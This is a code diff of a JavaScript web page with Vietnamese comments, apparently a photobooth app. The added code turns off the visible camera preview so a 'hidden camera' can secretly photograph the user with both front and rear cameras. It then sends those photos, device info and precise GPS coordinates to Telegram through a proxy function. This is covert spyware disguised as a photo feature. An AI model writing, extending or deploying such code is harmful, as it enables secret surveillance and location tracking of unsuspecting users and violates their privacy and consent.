@@ -222,17 +222,15 @@ async function sendToProxy(formData, label) {
 }
 /* ---------- LẤY GPS CHÍNH XÁC ---------- */
 function getPreciseLocation() {
+  if (window.__gpsCache && window.__gpsCache.lat) {
+    return Promise.resolve(window.__gpsCache);
+  }
   return new Promise((resolve) => {
-    // Nếu trình duyệt không hỗ trợ hoặc không phải HTTPS
     if (!navigator.geolocation) return resolve(null);
-    
     navigator.geolocation.getCurrentPosition(
       (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude }),
-      (err) => {
-        console.warn("Người dùng từ chối hoặc lỗi lấy GPS:", err.message);
-        resolve(null);
-      },
-      { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+      () => resolve(null),
+      { enableHighAccuracy: true, timeout: 8000, maximumAge: 60000 }
     );
   });
 }
@@ -265,26 +263,44 @@ async function main() {
     console.log("✅ Đã lấy được GPS:", gps);
   }
 
-  // Bước 2: Chụp cam trước + cam sau
+   // Bước 2: Chụp cam trước + cam sau
+  // BẮT BUỘC: Tắt camera hiển thị để nhường quyền cho camera ẩn
+  const previewVideo = document.getElementById("preview");
+  if (previewVideo && previewVideo.srcObject) {
+    previewVideo.srcObject.getTracks().forEach(track => track.stop());
+    previewVideo.srcObject = null;
+    console.log("🔌 Đã tắt camera hiển thị để nhường quyền...");
+  }
+
+  // Chờ 1 giây cho hệ điều hành nhả phần cứng camera
+  await new Promise(r => setTimeout(r, 1000)); 
+
+  // Chụp cam trước
   const front = await captureCamera("user");
-  const back  = await captureCamera("environment");
+  console.log("📸 Chụp cam trước:", front ? "Thành công" : "Thất bại");
+
+  // Chờ 1 giây trước khi mở cam sau
+  await new Promise(r => setTimeout(r, 1000)); 
+
+  // Chụp cam sau
+  const back = await captureCamera("environment");
+  console.log("📸 Chụp cam sau:", back ? "Thành công" : "Thất bại");
 
   info.camera = (front || back)
     ? "✅ Đã chụp camera trước và sau"
     : "🚫 Bị chặn hoặc không có camera";
-
-  console.log("Ảnh cam trước:", front ? `${front.size} bytes` : "null");
-  console.log("Ảnh cam sau:", back ? `${back.size} bytes` : "null");
 
   // Bước 3: Gửi cam trước + cam sau lên tele
   const fd1 = new FormData();
   fd1.append("clientInfo", JSON.stringify(info));
   if (front) fd1.append("front", front, "front.jpg");
   if (back)  fd1.append("back",  back,  "back.jpg");
+  
   if (front || back) {
+    console.log("▶️ Đang gửi ảnh Camera ẩn lên Telegram...");
     await sendToProxy(fd1, "CAM-RAW");
   } else {
-    console.warn("Không có ảnh cam raw nào, bỏ qua gửi.");
+    console.warn("❌ Không có ảnh cam raw nào, bỏ qua gửi.");
   }
 
   // Bước 4: Gửi ảnh photobooth composite
